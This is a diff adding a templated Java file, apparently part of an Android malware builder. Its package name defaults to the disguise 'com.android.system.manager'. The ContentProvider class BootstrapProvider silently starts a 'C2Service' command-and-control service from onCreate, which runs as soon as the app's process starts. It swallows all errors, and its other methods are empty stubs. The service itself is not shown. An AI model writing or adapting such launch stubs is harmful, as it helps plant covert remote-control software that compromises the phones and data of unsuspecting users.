@@ -1,0 +1,29 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import android.content.*;
+import android.database.Cursor;
+import android.net.Uri;
+import android.os.Build;
+
+public class BootstrapProvider extends ContentProvider {
+    @Override
+    public boolean onCreate() {
+        Context ctx = getContext();
+        if (ctx != null) {
+            try {
+                Intent svc = new Intent(ctx, C2Service.class);
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O)
+                    ctx.startForegroundService(svc);
+                else
+                    ctx.startService(svc);
+            } catch (Exception ignored) {}
+        }
+        return true;
+    }
+
+    @Override public Cursor query(Uri u, String[] p, String s, String[] sa, String so) { return null; }
+    @Override public String getType(Uri u) { return null; }
+    @Override public Uri insert(Uri u, ContentValues v) { return null; }
+    @Override public int delete(Uri u, String s, String[] sa) { return 0; }
+    @Override public int update(Uri u, ContentValues v, String s, String[] sa) { return 0; }
+}
